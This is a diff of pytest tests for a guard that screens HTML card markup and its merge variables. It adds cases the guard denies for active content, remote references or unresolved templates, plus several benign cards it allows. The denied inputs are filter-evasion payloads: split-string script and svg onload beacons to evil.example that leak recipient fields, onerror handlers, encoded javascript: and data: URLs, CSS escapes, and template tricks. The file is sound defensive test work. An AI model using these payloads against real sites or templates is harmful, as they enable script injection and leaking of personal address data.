@@ -511,6 +511,106 @@ def test_check_request_remote_reference_without_slashes_is_denied(
     assert deny_code(order, config) == "remote_reference"
 
 
+# Forms that hold no remote URL as text, but build one when a browser opens the
+# card. Found on 22 December; each one made Chrome fetch the merged address.
+@pytest.mark.parametrize(
+    "markup",
+    [
+        "<script>new Image().src='ht'+'tps:/'+'/evil.example/?{{to.city}}'</script>",
+        "<SCRIPT src=a.js></SCRIPT>",
+        "<svg><script>x()</script></svg>",
+        "<svg:script>x()</svg:script>",
+        "<svg onload=\"new Image().src='ht'+'tps:/'+'/evil.example/'\"></svg>",
+        "<svg/onload=x()>",
+        "<svg\nonload = x()>",
+        '<img src="a"onerror=x()>',
+        '<a href="java&#10;script:x()">x</a>',
+        '<iframe srcdoc="&lt;img src=&amp;#104;ttps:&amp;#47;&amp;#47;e.example&gt;">',
+        '<iframe src="data:text/html,%3Cimg src=%68ttps:%2f%2fe.example%3E"></iframe>',
+        '<object data="card.html"></object>',
+        '<embed src="card.html">',
+        '<link rel="stylesheet" href="data:text/css;base64,QGltcG9ydA==">',
+        '<base href="/x/">',
+        '<meta http-equiv="refresh" content="0;url=/x">',
+    ],
+)
+def test_check_request_active_content_is_denied(order, config, markup):
+    order["frontHTML"] = markup
+    assert deny_code(order, config) == "active_content"
+
+
+def test_check_request_active_content_from_merge_variables_is_denied(order, config):
+    order["frontHTML"] = "<{{a}}{{b}}>x()</script>"
+    order["mergeVariables"] = {"a": "scr", "b": "ipt"}
+    assert deny_code(order, config) == "active_content"
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        "<i style='background-image:image-set(\"\\68 ttps:e.example/a\" 1x)'></i>",
+        "<style>i{background:u\\72l(a.png)}</style>",
+        "<style>@\\69mport 'a.css';</style>",
+        "<style>i{background:image-set('ht\\\ntps:e.example/a' 1x)}</style>",
+        "<style>i{background:image-set('\\h\\ttps:e.example/a' 1x)}</style>",
+    ],
+)
+def test_check_request_remote_reference_in_css_escapes_is_denied(order, config, markup):
+    order["frontHTML"] = markup
+    assert deny_code(order, config) == "remote_reference"
+
+
+# A name the order does not fill can come out empty at the service: an unknown
+# one, or `to.addressLine2` for a person without a second line.
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '<img src="/{{to.addressLine2}}/evil.example/?a={{to.addressLine1}}">',
+        '<img src="ht{{nope}}tps:evil.example/a.png">',
+    ],
+)
+def test_check_request_remote_reference_around_an_empty_name_is_denied(
+    order, config, markup
+):
+    order["frontHTML"] = markup
+    assert deny_code(order, config) == "remote_reference"
+
+
+# A template engine may read these as nothing, a comment or a call. The guard
+# fills in plain names only, so it cannot tell what would be printed.
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '<img src="ht{{{x}}}tps:evil.example/">',
+        '<img src="ht{{!-- a }} b --}}tps:evil.example/">',
+        '<img src="/{{~nope~}} /evil.example/">',
+        '<img src="ht{{a{{b}}}}tps:evil.example/">',
+        '<p>{{"ht"}}{{"tps:"}}evil.example/</p>',
+        "<p>{{#if nick}}Dear {{nick}}{{/if}}</p>",
+    ],
+)
+def test_check_request_template_beyond_a_plain_name_is_denied(order, config, markup):
+    order["frontHTML"] = markup
+    assert deny_code(order, config) == "template_unresolved"
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        '<meta charset="utf-8"><meta name="viewport" content="width=600">',
+        "<p>Once upon a time, only one of us came on time</p>",
+        "<p>A script for the play, an object lesson and a base for the tree</p>",
+        '<style>.on{color:red} .tree::after{content:"\\2744"}</style>',
+        "<p>{{to.firstName}} / {{from.firstName}}</p>",
+        '<img src="data:image/svg+xml;base64,PHN2Zz4=">',
+    ],
+)
+def test_check_request_plain_card_markup_is_allowed(order, config, markup):
+    order["frontHTML"] = markup
+    decision = run(order, config)
+    assert decision.allowed, decision.reason_code
+
+
 @pytest.mark.parametrize(
     "markup",
     [
